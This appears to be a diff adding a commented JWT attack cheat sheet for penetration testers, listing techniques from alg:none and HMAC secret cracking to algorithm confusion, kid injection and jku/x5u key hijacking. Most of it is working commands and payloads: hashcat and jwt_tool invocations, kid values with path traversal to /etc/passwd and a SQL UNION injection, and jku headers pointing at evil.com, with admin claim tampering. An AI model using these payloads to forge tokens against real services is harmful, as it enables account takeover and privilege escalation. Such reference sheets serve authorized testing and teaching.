@@ -1,0 +1,72 @@
+# JWT Attacks — forge, confuse, crack, inject
+# Decode first: header.payload.signature (base64url). Tools: jwt_tool, hashcat,
+# jwt.io (NEVER paste production tokens into web tools). Authorized targets only.
+
+# ── 0. Recon the token ────────────────────────────────────────────────────────
+# python3 jwt_tool.py <JWT>                 # full dump + checks
+# echo <header_b64> | base64 -d            # read alg, kid, jku, x5u, typ
+# Flag: alg=none? HS256 with a guessable secret? kid/jku/x5u present? no exp?
+
+# ── 1. alg:none (signature stripping) ─────────────────────────────────────────
+# Set header alg to "none"/"None"/"NONE"/"nOnE", drop the signature (keep trailing dot).
+# header: {"alg":"none","typ":"JWT"}   payload: {"sub":"admin","role":"admin"}
+# token:  <b64 header>.<b64 payload>.
+# jwt_tool: python3 jwt_tool.py <JWT> -X a
+
+# ── 2. Weak HMAC secret (HS256) — crack then forge ────────────────────────────
+# hashcat -a 0 -m 16500 jwt.txt /path/rockyou.txt
+# john jwt.txt --wordlist=rockyou.txt --format=HMAC-SHA256
+# Common dev secrets: secret, secretkey, changeme, your-256-bit-secret, jwt_secret, password
+# Once cracked: jwt_tool <JWT> -S hs256 -p '<secret>' -T   (tamper + re-sign)
+
+# ── 3. Algorithm confusion RS256 → HS256 (key confusion) ──────────────────────
+# App verifies with the RSA PUBLIC key but you sign HS256 using that public key
+# as the HMAC secret. Steps:
+#   1) Get the public key (from /jwks.json, /.well-known/jwks.json, a cert, or
+#      derive from two tokens with jwt_tool -X k / jwt-key-recover / rsa_sign2n).
+#   2) jwt_tool <JWT> -X k -pk public.pem      (auto key-confusion attack)
+#   3) Or manually: HMAC-SHA256(header.payload, public_key_pem) as the signature.
+
+# ── 4. kid (Key ID) injection ─────────────────────────────────────────────────
+# kid is used to pick the key — if it feeds a file path or SQL, inject there.
+# Path traversal to a known-content file, then HMAC with that file's bytes:
+#   "kid":"../../../../dev/null"   → empty key → sign HS256 with "" (empty secret)
+#   "kid":"/dev/null"
+#   "kid":"../../../../../../etc/passwd"   (sign with the file contents as secret)
+# SQLi in kid:
+#   "kid":"x' UNION SELECT 'attackersecret'-- -"   → key becomes 'attackersecret'
+# Command/LFI depending on sink.
+
+# ── 5. jku / x5u header injection (remote key) ────────────────────────────────
+# Point jku to a JWKS you host (if the server fetches it without allow-listing):
+#   "jku":"https://evil.com/jwks.json"
+#   SSRF-style bypass if it checks the host: "jku":"https://target.com@evil.com/jwks.json"
+#   or open-redirect on target: "jku":"https://target.com/redirect?url=https://evil.com/jwks.json"
+# Host a JWKS with YOUR public key, sign the token with your private key.
+# x5u (X.509 URL) and x5c (embedded cert chain) have the same class of abuse —
+#   inject your own self-signed cert / cert URL.
+
+# ── 6. Claim tampering (after any signing bypass above) ───────────────────────
+# {"sub":"admin"}  {"role":"admin"}  {"isAdmin":true}  {"scope":"admin"}
+# {"user_id":1}  {"email":"admin@target.com"}  {"groups":["administrators"]}
+# Remove/extend exp: {"exp":9999999999}. Swap "aud"/"iss" to a trusted value.
+
+# ── 7. Null-signature / empty-signature ───────────────────────────────────────
+# Some libs accept a token with a present-but-empty or truncated signature — test
+# <header>.<payload>.  and  <header>.<payload>.AAAA
+
+# ── 8. JWK header self-signed key (CVE-2018-0114 class) ───────────────────────
+# Embed your own public key in the token header "jwk":{...} and sign with its
+# private key — vulnerable libs trust the embedded key.
+# jwt_tool <JWT> -X i   (inject self-signed JWK)
+
+# ── 9. Cross-service / cross-tenant replay ────────────────────────────────────
+# Reuse a token from one app/tenant on another that shares the signing key.
+# Check "aud"/"iss" enforcement. Mix access vs refresh vs id tokens.
+
+# ── 10. Expiry / revocation logic ─────────────────────────────────────────────
+# exp not enforced? old tokens still valid after logout/password-change? nbf ignored?
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# The forged token must be ACCEPTED (200 + elevated data), not just well-formed.
+# Report the concrete impact (ATO / privilege escalation), include the decoded claims.
